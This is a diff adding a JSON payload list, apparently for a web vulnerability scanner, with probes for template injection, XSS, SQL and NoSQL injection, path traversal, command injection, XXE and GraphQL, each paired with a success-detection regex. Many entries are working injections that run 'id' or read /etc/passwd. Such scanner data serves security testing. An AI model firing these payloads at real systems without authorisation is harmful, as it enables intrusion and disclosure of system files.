@@ -1,0 +1,507 @@
+[
+ {
+  "class": "ssti",
+  "payload": "{{EXPR}}",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "${EXPR}",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "<%= EXPR %>",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "#{EXPR}",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "{{{EXPR}}}",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "${{EXPR}}",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "[[EXPR]]",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "{{=EXPR}}",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "#set($x=EXPR)${x}",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "@(EXPR)",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "{@EXPR}",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "*{EXPR}",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "[% EXPR %]",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "[%= EXPR %]",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "<?=EXPR?>",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "${= EXPR}",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "{{# EXPR }}",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "<% EXPR %>",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "<# EXPR #>",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "[- EXPR -]",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "[=EXPR]",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "]][[ EXPR ]]",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "{EXPR}",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "{{% EXPR %}}",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "{{<% EXPR %>}}",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "${xyz|EXPR}",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "}}{{EXPR}}{{",
+  "pattern": "{EXPR_VALUE}"
+ },
+ {
+  "class": "ssti",
+  "payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+  "pattern": "uid=\\d+\\([a-zA-Z0-9_-]+\\)\\s*(?:gid=|groups=)"
+ },
+ {
+  "class": "ssti",
+  "payload": "<#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"id\")}",
+  "pattern": "uid=\\d+\\([a-zA-Z0-9_-]+\\)\\s*(?:gid=|groups=)"
+ },
+ {
+  "class": "ssti",
+  "payload": "*{T(java.lang.Runtime).getRuntime().exec('id')}",
+  "pattern": "uid=\\d+\\([a-zA-Z0-9_-]+\\)\\s*(?:gid=|groups=)"
+ },
+ {
+  "class": "ssti",
+  "payload": "<%= system('id') %>",
+  "pattern": "uid=\\d+\\([a-zA-Z0-9_-]+\\)\\s*(?:gid=|groups=)"
+ },
+ {
+  "class": "xss",
+  "payload": "<script>alert({RANDOM})</script>",
+  "pattern": "<script>alert\\({RANDOM}\\)</script>"
+ },
+ {
+  "class": "xss",
+  "payload": "\"><img src=x onerror=alert({RANDOM})>",
+  "pattern": "\"><img\\ src=x\\ onerror=alert\\({RANDOM}\\)>"
+ },
+ {
+  "class": "xss",
+  "payload": "'><svg onload=alert({RANDOM})>",
+  "pattern": "'><svg\\ onload=alert\\({RANDOM}\\)>"
+ },
+ {
+  "class": "xss",
+  "payload": "</textarea><script>alert({RANDOM})</script>",
+  "pattern": "</textarea><script>alert\\({RANDOM}\\)</script>"
+ },
+ {
+  "class": "xss",
+  "payload": "\" onmouseover=\"alert({RANDOM})\"",
+  "pattern": "\"\\ onmouseover=\"alert\\({RANDOM}\\)\""
+ },
+ {
+  "class": "sqli",
+  "payload": "'",
+  "pattern": "(?i)PDOException|SQLSTATE\\[|SQL syntax.*?MySQL|Warning.*?\\Wmysqli?_|MySQLSyntaxErrorException|valid MySQL result|check the manual that (?:corresponds to|fits) your MySQL server version|Unknown column .+ in .field list\\.|com\\.mysql\\.jdbc|PostgreSQL.*?ERROR|Warning.*?\\Wpg_|valid PostgreSQL result|Npgsql\\.|PG::SyntaxError:|org\\.postgresql\\.util\\.PSQLException|ERROR:\\s\\ssyntax error at or near|Driver.*? SQL[\\-_ ]*Server|OLE DB.*? SQL Server|Warning.*?\\W(?:mssql|sqlsrv)_|Unclosed quotation mark after the character string|\\bORA-\\d{5}|Oracle error|quoted string not properly terminated|SQL command not properly ended|CLI Driver.*?DB2|DB2 SQL error|Dynamic SQL Error|org\\.firebirdsql\\.jdbc|SQLite/JDBCDriver|SQLite\\.Exception|SQLITE_ERROR|sqlite3\\.OperationalError|Syntax error: Encountered|org\\.apache\\.derby|ERROR 42X01|Sybase message|Ingres SQLSTATE"
+ },
+ {
+  "class": "sqli",
+  "payload": "\"",
+  "pattern": "(?i)PDOException|SQLSTATE\\[|SQL syntax.*?MySQL|Warning.*?\\Wmysqli?_|MySQLSyntaxErrorException|valid MySQL result|check the manual that (?:corresponds to|fits) your MySQL server version|Unknown column .+ in .field list\\.|com\\.mysql\\.jdbc|PostgreSQL.*?ERROR|Warning.*?\\Wpg_|valid PostgreSQL result|Npgsql\\.|PG::SyntaxError:|org\\.postgresql\\.util\\.PSQLException|ERROR:\\s\\ssyntax error at or near|Driver.*? SQL[\\-_ ]*Server|OLE DB.*? SQL Server|Warning.*?\\W(?:mssql|sqlsrv)_|Unclosed quotation mark after the character string|\\bORA-\\d{5}|Oracle error|quoted string not properly terminated|SQL command not properly ended|CLI Driver.*?DB2|DB2 SQL error|Dynamic SQL Error|org\\.firebirdsql\\.jdbc|SQLite/JDBCDriver|SQLite\\.Exception|SQLITE_ERROR|sqlite3\\.OperationalError|Syntax error: Encountered|org\\.apache\\.derby|ERROR 42X01|Sybase message|Ingres SQLSTATE"
+ },
+ {
+  "class": "sqli",
+  "payload": ";",
+  "pattern": "(?i)PDOException|SQLSTATE\\[|SQL syntax.*?MySQL|Warning.*?\\Wmysqli?_|MySQLSyntaxErrorException|valid MySQL result|check the manual that (?:corresponds to|fits) your MySQL server version|Unknown column .+ in .field list\\.|com\\.mysql\\.jdbc|PostgreSQL.*?ERROR|Warning.*?\\Wpg_|valid PostgreSQL result|Npgsql\\.|PG::SyntaxError:|org\\.postgresql\\.util\\.PSQLException|ERROR:\\s\\ssyntax error at or near|Driver.*? SQL[\\-_ ]*Server|OLE DB.*? SQL Server|Warning.*?\\W(?:mssql|sqlsrv)_|Unclosed quotation mark after the character string|\\bORA-\\d{5}|Oracle error|quoted string not properly terminated|SQL command not properly ended|CLI Driver.*?DB2|DB2 SQL error|Dynamic SQL Error|org\\.firebirdsql\\.jdbc|SQLite/JDBCDriver|SQLite\\.Exception|SQLITE_ERROR|sqlite3\\.OperationalError|Syntax error: Encountered|org\\.apache\\.derby|ERROR 42X01|Sybase message|Ingres SQLSTATE"
+ },
+ {
+  "class": "sqli",
+  "payload": "' OR 1=1--",
+  "pattern": "(?i)PDOException|SQLSTATE\\[|SQL syntax.*?MySQL|Warning.*?\\Wmysqli?_|MySQLSyntaxErrorException|valid MySQL result|check the manual that (?:corresponds to|fits) your MySQL server version|Unknown column .+ in .field list\\.|com\\.mysql\\.jdbc|PostgreSQL.*?ERROR|Warning.*?\\Wpg_|valid PostgreSQL result|Npgsql\\.|PG::SyntaxError:|org\\.postgresql\\.util\\.PSQLException|ERROR:\\s\\ssyntax error at or near|Driver.*? SQL[\\-_ ]*Server|OLE DB.*? SQL Server|Warning.*?\\W(?:mssql|sqlsrv)_|Unclosed quotation mark after the character string|\\bORA-\\d{5}|Oracle error|quoted string not properly terminated|SQL command not properly ended|CLI Driver.*?DB2|DB2 SQL error|Dynamic SQL Error|org\\.firebirdsql\\.jdbc|SQLite/JDBCDriver|SQLite\\.Exception|SQLITE_ERROR|sqlite3\\.OperationalError|Syntax error: Encountered|org\\.apache\\.derby|ERROR 42X01|Sybase message|Ingres SQLSTATE"
+ },
+ {
+  "class": "sqli",
+  "payload": "' UNION SELECT NULL--",
+  "pattern": "(?i)PDOException|SQLSTATE\\[|SQL syntax.*?MySQL|Warning.*?\\Wmysqli?_|MySQLSyntaxErrorException|valid MySQL result|check the manual that (?:corresponds to|fits) your MySQL server version|Unknown column .+ in .field list\\.|com\\.mysql\\.jdbc|PostgreSQL.*?ERROR|Warning.*?\\Wpg_|valid PostgreSQL result|Npgsql\\.|PG::SyntaxError:|org\\.postgresql\\.util\\.PSQLException|ERROR:\\s\\ssyntax error at or near|Driver.*? SQL[\\-_ ]*Server|OLE DB.*? SQL Server|Warning.*?\\W(?:mssql|sqlsrv)_|Unclosed quotation mark after the character string|\\bORA-\\d{5}|Oracle error|quoted string not properly terminated|SQL command not properly ended|CLI Driver.*?DB2|DB2 SQL error|Dynamic SQL Error|org\\.firebirdsql\\.jdbc|SQLite/JDBCDriver|SQLite\\.Exception|SQLITE_ERROR|sqlite3\\.OperationalError|Syntax error: Encountered|org\\.apache\\.derby|ERROR 42X01|Sybase message|Ingres SQLSTATE"
+ },
+ {
+  "class": "sqli",
+  "payload": "' UNION SELECT 1,user(),database()--",
+  "pattern": "(?i)root@|information_schema"
+ },
+ {
+  "class": "sqli",
+  "payload": "1 AND SLEEP({TIME})",
+  "pattern": null
+ },
+ {
+  "class": "sqli",
+  "payload": "1 AND (SELECT*FROM(SELECT(SLEEP({TIME})))a)",
+  "pattern": null
+ },
+ {
+  "class": "sqli",
+  "payload": "1 AND 0 IN (SELECT SLEEP({TIME}))-- -",
+  "pattern": null
+ },
+ {
+  "class": "sqli",
+  "payload": "1' AND SLEEP({TIME})-- -",
+  "pattern": null
+ },
+ {
+  "class": "sqli",
+  "payload": "1' AND SLEEP({TIME}) AND '1'='1",
+  "pattern": null
+ },
+ {
+  "class": "sqli",
+  "payload": "1' XOR(IF(NOW()=SYSDATE(),SLEEP({TIME}),0))XOR'Z",
+  "pattern": null
+ },
+ {
+  "class": "sqli",
+  "payload": "1\" AND SLEEP({TIME}) AND \"1\"=\"1",
+  "pattern": null
+ },
+ {
+  "class": "sqli",
+  "payload": "1 OR pg_sleep({TIME})-- -",
+  "pattern": null
+ },
+ {
+  "class": "sqli",
+  "payload": "1'; SELECT pg_sleep({TIME})-- -",
+  "pattern": null
+ },
+ {
+  "class": "sqli",
+  "payload": "1; WAITFOR DELAY '0:0:{TIME}'-- -",
+  "pattern": null
+ },
+ {
+  "class": "sqli",
+  "payload": "1'; WAITFOR DELAY '0:0:{TIME}'-- -",
+  "pattern": null
+ },
+ {
+  "class": "lfi",
+  "payload": "/etc/passwd",
+  "pattern": "root:.*?:0:0:"
+ },
+ {
+  "class": "lfi",
+  "payload": "../etc/passwd",
+  "pattern": "root:.*?:0:0:"
+ },
+ {
+  "class": "lfi",
+  "payload": "../../etc/passwd",
+  "pattern": "root:.*?:0:0:"
+ },
+ {
+  "class": "lfi",
+  "payload": "../../../etc/passwd",
+  "pattern": "root:.*?:0:0:"
+ },
+ {
+  "class": "lfi",
+  "payload": "../../../../../etc/passwd",
+  "pattern": "root:.*?:0:0:"
+ },
+ {
+  "class": "lfi",
+  "payload": "../../../../../../../../../etc/passwd",
+  "pattern": "root:.*?:0:0:"
+ },
+ {
+  "class": "lfi",
+  "payload": "/../../../../etc/passwd",
+  "pattern": "root:.*?:0:0:"
+ },
+ {
+  "class": "lfi",
+  "payload": "../../../etc/passwd%00",
+  "pattern": "root:.*?:0:0:"
+ },
+ {
+  "class": "lfi",
+  "payload": "%252e%252e%252fetc%252fpasswd",
+  "pattern": "root:.*?:0:0:"
+ },
+ {
+  "class": "rce",
+  "payload": ";id",
+  "pattern": "uid=\\d+\\([a-zA-Z0-9_-]+\\)\\s*(?:gid=|groups=)"
+ },
+ {
+  "class": "rce",
+  "payload": "|id",
+  "pattern": "uid=\\d+\\([a-zA-Z0-9_-]+\\)\\s*(?:gid=|groups=)"
+ },
+ {
+  "class": "rce",
+  "payload": "&&id",
+  "pattern": "uid=\\d+\\([a-zA-Z0-9_-]+\\)\\s*(?:gid=|groups=)"
+ },
+ {
+  "class": "rce",
+  "payload": "$(id)",
+  "pattern": "uid=\\d+\\([a-zA-Z0-9_-]+\\)\\s*(?:gid=|groups=)"
+ },
+ {
+  "class": "rce",
+  "payload": "`id`",
+  "pattern": "uid=\\d+\\([a-zA-Z0-9_-]+\\)\\s*(?:gid=|groups=)"
+ },
+ {
+  "class": "rce",
+  "payload": "\nid",
+  "pattern": "uid=\\d+\\([a-zA-Z0-9_-]+\\)\\s*(?:gid=|groups=)"
+ },
+ {
+  "class": "rce",
+  "payload": "; cat /etc/passwd",
+  "pattern": "root:.*?:0:0:"
+ },
+ {
+  "class": "rce",
+  "payload": "| cat /etc/passwd",
+  "pattern": "root:.*?:0:0:"
+ },
+ {
+  "class": "rce",
+  "payload": "&& cat /etc/passwd",
+  "pattern": "root:.*?:0:0:"
+ },
+ {
+  "class": "rce",
+  "payload": "; cat${IFS}/etc/passwd",
+  "pattern": "root:.*?:0:0:"
+ },
+ {
+  "class": "rce",
+  "payload": "& whoami /all",
+  "pattern": "(?i)NT AUTHORITY|BUILTIN\\\\"
+ },
+ {
+  "class": "xxe",
+  "payload": "<!DOCTYPE xxe [ <!ENTITY xxe SYSTEM \"file:///etc/passwd\"> ]><x>&xxe;</x>",
+  "pattern": "root:.*?:0:0:"
+ },
+ {
+  "class": "xxe",
+  "payload": "<!DOCTYPE xxe [ <!ENTITY xxe SYSTEM \"file:///c:/windows/win.ini\"> ]><x>&xxe;</x>",
+  "pattern": "for 16-bit app support"
+ },
+ {
+  "class": "xxe",
+  "payload": "<?xml version=\"1.0\" encoding=\"ISO-8859-1\"?><!DOCTYPE foo [<!ELEMENT foo ANY ><!ENTITY xxe SYSTEM \"file:///etc/passwd\" >]><foo>&xxe;</foo>",
+  "pattern": "root:.*?:0:0:"
+ },
+ {
+  "class": "xxe",
+  "payload": "<foo xmlns:xi=\"http://www.w3.org/2001/XInclude\"><xi:include parse=\"text\" href=\"file:///etc/passwd\"/></foo>",
+  "pattern": "root:.*?:0:0:"
+ },
+ {
+  "class": "xxe",
+  "payload": "<foo xmlns:xi=\"http://www.w3.org/2001/XInclude\"><xi:include parse=\"text\" href=\"file:///C:/Windows/win.ini\"/></foo>",
+  "pattern": "for 16-bit app support"
+ },
+ {
+  "class": "errdisclosure",
+  "payload": "null",
+  "pattern": "(?i)Traceback \\(most recent call last\\)|Fatal error:|Parse error:|in /[a-zA-Z0-9_/.-]{5,}\\.php on line \\d+|Undefined (?:variable|index|offset):|Call to undefined|Whoops[,!]|NullPointerException|ClassCastException|ArrayIndexOutOfBoundsException|ActiveRecord::RecordNotFound|ActionController::RoutingError|django\\.[a-z]+\\.[A-Za-z]+Error|An unhandled exception occurred|UnhandledPromiseRejectionWarning|\\$_SERVER\\["
+ },
+ {
+  "class": "errdisclosure",
+  "payload": "undefined",
+  "pattern": "(?i)Traceback \\(most recent call last\\)|Fatal error:|Parse error:|in /[a-zA-Z0-9_/.-]{5,}\\.php on line \\d+|Undefined (?:variable|index|offset):|Call to undefined|Whoops[,!]|NullPointerException|ClassCastException|ArrayIndexOutOfBoundsException|ActiveRecord::RecordNotFound|ActionController::RoutingError|django\\.[a-z]+\\.[A-Za-z]+Error|An unhandled exception occurred|UnhandledPromiseRejectionWarning|\\$_SERVER\\["
+ },
+ {
+  "class": "errdisclosure",
+  "payload": ")(#{",
+  "pattern": "(?i)Traceback \\(most recent call last\\)|Fatal error:|Parse error:|in /[a-zA-Z0-9_/.-]{5,}\\.php on line \\d+|Undefined (?:variable|index|offset):|Call to undefined|Whoops[,!]|NullPointerException|ClassCastException|ArrayIndexOutOfBoundsException|ActiveRecord::RecordNotFound|ActionController::RoutingError|django\\.[a-z]+\\.[A-Za-z]+Error|An unhandled exception occurred|UnhandledPromiseRejectionWarning|\\$_SERVER\\["
+ },
+ {
+  "class": "errdisclosure",
+  "payload": "{\"a\":1}",
+  "pattern": "(?i)Traceback \\(most recent call last\\)|Fatal error:|Parse error:|in /[a-zA-Z0-9_/.-]{5,}\\.php on line \\d+|Undefined (?:variable|index|offset):|Call to undefined|Whoops[,!]|NullPointerException|ClassCastException|ArrayIndexOutOfBoundsException|ActiveRecord::RecordNotFound|ActionController::RoutingError|django\\.[a-z]+\\.[A-Za-z]+Error|An unhandled exception occurred|UnhandledPromiseRejectionWarning|\\$_SERVER\\["
+ },
+ {
+  "class": "errdisclosure",
+  "payload": "<?xml version=\"1.0\"?>",
+  "pattern": "(?i)Traceback \\(most recent call last\\)|Fatal error:|Parse error:|in /[a-zA-Z0-9_/.-]{5,}\\.php on line \\d+|Undefined (?:variable|index|offset):|Call to undefined|Whoops[,!]|NullPointerException|ClassCastException|ArrayIndexOutOfBoundsException|ActiveRecord::RecordNotFound|ActionController::RoutingError|django\\.[a-z]+\\.[A-Za-z]+Error|An unhandled exception occurred|UnhandledPromiseRejectionWarning|\\$_SERVER\\["
+ },
+ {
+  "class": "errdisclosure",
+  "payload": "\\u0000",
+  "pattern": "(?i)Traceback \\(most recent call last\\)|Fatal error:|Parse error:|in /[a-zA-Z0-9_/.-]{5,}\\.php on line \\d+|Undefined (?:variable|index|offset):|Call to undefined|Whoops[,!]|NullPointerException|ClassCastException|ArrayIndexOutOfBoundsException|ActiveRecord::RecordNotFound|ActionController::RoutingError|django\\.[a-z]+\\.[A-Za-z]+Error|An unhandled exception occurred|UnhandledPromiseRejectionWarning|\\$_SERVER\\["
+ },
+ {
+  "class": "errdisclosure",
+  "payload": "-1",
+  "pattern": "(?i)Traceback \\(most recent call last\\)|Fatal error:|Parse error:|in /[a-zA-Z0-9_/.-]{5,}\\.php on line \\d+|Undefined (?:variable|index|offset):|Call to undefined|Whoops[,!]|NullPointerException|ClassCastException|ArrayIndexOutOfBoundsException|ActiveRecord::RecordNotFound|ActionController::RoutingError|django\\.[a-z]+\\.[A-Za-z]+Error|An unhandled exception occurred|UnhandledPromiseRejectionWarning|\\$_SERVER\\["
+ },
+ {
+  "class": "errdisclosure",
+  "payload": "9999999999",
+  "pattern": "(?i)Traceback \\(most recent call last\\)|Fatal error:|Parse error:|in /[a-zA-Z0-9_/.-]{5,}\\.php on line \\d+|Undefined (?:variable|index|offset):|Call to undefined|Whoops[,!]|NullPointerException|ClassCastException|ArrayIndexOutOfBoundsException|ActiveRecord::RecordNotFound|ActionController::RoutingError|django\\.[a-z]+\\.[A-Za-z]+Error|An unhandled exception occurred|UnhandledPromiseRejectionWarning|\\$_SERVER\\["
+ },
+ {
+  "class": "errdisclosure",
+  "payload": "0.0/0",
+  "pattern": "(?i)Traceback \\(most recent call last\\)|Fatal error:|Parse error:|in /[a-zA-Z0-9_/.-]{5,}\\.php on line \\d+|Undefined (?:variable|index|offset):|Call to undefined|Whoops[,!]|NullPointerException|ClassCastException|ArrayIndexOutOfBoundsException|ActiveRecord::RecordNotFound|ActionController::RoutingError|django\\.[a-z]+\\.[A-Za-z]+Error|An unhandled exception occurred|UnhandledPromiseRejectionWarning|\\$_SERVER\\["
+ },
+ {
+  "class": "errdisclosure",
+  "payload": "'",
+  "pattern": "(?i)Traceback \\(most recent call last\\)|Fatal error:|Parse error:|in /[a-zA-Z0-9_/.-]{5,}\\.php on line \\d+|Undefined (?:variable|index|offset):|Call to undefined|Whoops[,!]|NullPointerException|ClassCastException|ArrayIndexOutOfBoundsException|ActiveRecord::RecordNotFound|ActionController::RoutingError|django\\.[a-z]+\\.[A-Za-z]+Error|An unhandled exception occurred|UnhandledPromiseRejectionWarning|\\$_SERVER\\["
+ },
+ {
+  "class": "errdisclosure",
+  "payload": "\"",
+  "pattern": "(?i)Traceback \\(most recent call last\\)|Fatal error:|Parse error:|in /[a-zA-Z0-9_/.-]{5,}\\.php on line \\d+|Undefined (?:variable|index|offset):|Call to undefined|Whoops[,!]|NullPointerException|ClassCastException|ArrayIndexOutOfBoundsException|ActiveRecord::RecordNotFound|ActionController::RoutingError|django\\.[a-z]+\\.[A-Za-z]+Error|An unhandled exception occurred|UnhandledPromiseRejectionWarning|\\$_SERVER\\["
+ },
+ {
+  "class": "errdisclosure",
+  "payload": "../",
+  "pattern": "(?i)Traceback \\(most recent call last\\)|Fatal error:|Parse error:|in /[a-zA-Z0-9_/.-]{5,}\\.php on line \\d+|Undefined (?:variable|index|offset):|Call to undefined|Whoops[,!]|NullPointerException|ClassCastException|ArrayIndexOutOfBoundsException|ActiveRecord::RecordNotFound|ActionController::RoutingError|django\\.[a-z]+\\.[A-Za-z]+Error|An unhandled exception occurred|UnhandledPromiseRejectionWarning|\\$_SERVER\\["
+ },
+ {
+  "class": "errdisclosure",
+  "payload": "../../../../",
+  "pattern": "(?i)Traceback \\(most recent call last\\)|Fatal error:|Parse error:|in /[a-zA-Z0-9_/.-]{5,}\\.php on line \\d+|Undefined (?:variable|index|offset):|Call to undefined|Whoops[,!]|NullPointerException|ClassCastException|ArrayIndexOutOfBoundsException|ActiveRecord::RecordNotFound|ActionController::RoutingError|django\\.[a-z]+\\.[A-Za-z]+Error|An unhandled exception occurred|UnhandledPromiseRejectionWarning|\\$_SERVER\\["
+ },
+ {
+  "class": "nosql",
+  "payload": "[$ne]=x",
+  "pattern": "(?i)MongoError|BSONTypeError|CastError|\\$where is not allowed|E11000 duplicate|cannot use \\$\\w+"
+ },
+ {
+  "class": "nosql",
+  "payload": "{\"$gt\":\"\"}",
+  "pattern": "(?i)MongoError|BSONTypeError|CastError|\\$where is not allowed|E11000 duplicate|cannot use \\$\\w+"
+ },
+ {
+  "class": "nosql",
+  "payload": "[$regex]=.*",
+  "pattern": "(?i)MongoError|BSONTypeError|CastError|\\$where is not allowed|E11000 duplicate|cannot use \\$\\w+"
+ },
+ {
+  "class": "nosql",
+  "payload": "[$where]=sleep({TIME}000)",
+  "pattern": null
+ },
+ {
+  "class": "graphql",
+  "payload": "{__typename}",
+  "pattern": "\\\"__typename\\\""
+ },
+ {
+  "class": "graphql",
+  "payload": "{__schema{types{name}}}",
+  "pattern": "(?i)\\\"__Schema\\\"|\\\"queryType\\\"|\\\"__Type\\\"|\\\"__schema\\\""
+ },
+ {
+  "class": "graphql",
+  "payload": "{__schema{queryType{name}types{name kind}}}",
+  "pattern": "(?i)\\\"__schema\\\"|\\\"queryType\\\""
+ },
+ {
+  "class": "graphql",
+  "payload": "{thisdefinitelydoesnotexist}",
+  "pattern": "(?i)Did you mean|Cannot query field|\\\"errors\\\".*\\\"message\\\""
+ },
+ {
+  "class": "graphql",
+  "payload": "query{users{id email}}",
+  "pattern": "(?i)\\\"users\\\":\\[|\\\"email\\\":\\\""
+ },
+ {
+  "class": "graphql",
+  "payload": "mutation{__typename}",
+  "pattern": "\\\"__typename\\\""
+ }
+]
